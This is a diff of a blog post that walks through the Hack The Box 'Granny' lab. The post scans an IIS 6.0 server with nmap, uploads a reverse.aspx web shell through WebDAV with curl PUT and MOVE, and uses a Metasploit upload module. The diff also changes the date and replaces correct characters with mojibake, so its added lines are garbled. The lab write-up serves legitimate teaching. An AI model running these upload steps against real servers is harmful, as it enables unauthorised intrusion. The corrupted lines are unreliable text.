@@ -1,7 +1,7 @@
 ---
 title: "Hackthebox Granny Walkthrough"
 description: "Hackthebox Granny Walkthrough"
-date: 2025-06-11
+date: 2026-12-10 18:50:47 +0530
 categories: [Walkthrough]
 tags: [hackthebox,Granny,Walkthrough,Windows]
 image :
@@ -16,8 +16,8 @@ image :
 - First we start with the nmap scan
 
 ```
-┌──(kali㉿kali)-[~/Desktop/Hackthebox/Labs/granny]
-└─$ nmap -sC -sV -p- 10.129.95.234 --min-rate=5000 -oN granny.nmap
+â”Œâ”€â”€(kaliã‰¿kali)-[~/Desktop/Hackthebox/Labs/granny]
+â””â”€$ nmap -sC -sV -p- 10.129.95.234 --min-rate=5000 -oN granny.nmap
 PORT   STATE SERVICE VERSION
 80/tcp open  http    Microsoft IIS httpd 6.0
 |_http-title: Under Construction
@@ -53,7 +53,7 @@ curl -X PUT http://10.129.95.234/reverse.txt -d @reverse.aspx
 curl -X MOVE -H "Destination: http://10.129.95.234/reverse.aspx" http://10.129.95.234/reverse.txt
 ```
 
-- to keep it simple i let metasploit handle the whole PUT→MOVE dance with the `exploit/windows/iis/iis_webdav_upload_asp` module , set my options and run it .
+- to keep it simple i let metasploit handle the whole PUTâ†’MOVE dance with the `exploit/windows/iis/iis_webdav_upload_asp` module , set my options and run it .
 
 ![](/assets/img/granny/20260213232050.png)
 
@@ -104,6 +104,6 @@ aa4beed1c0584445ab463a6747bd06e9
 
 ## <span style="color: DarkSalmon;"><b># Final Thoughts</b></span>
 --------
-I hope this blog continues to be helpful in your learning journey!. If you find this blog helpful, I’d love to hear your thoughts ; my inbox is always open for feedback. Please excuse any typos, and feel free to point them out so I can correct them. Thanks for understanding and happy learning!. You can contact me on Linkedin and Twitter <br>
+I hope this blog continues to be helpful in your learning journey!. If you find this blog helpful, Iâ€™d love to hear your thoughts ; my inbox is always open for feedback. Please excuse any typos, and feel free to point them out so I can correct them. Thanks for understanding and happy learning!. You can contact me on Linkedin and Twitter <br>
 [linkdin](https://www.linkedin.com/in/hitesh-sharma-413862245/) <br>
 [Twitter](https://x.com/Archtrmntor)<br>
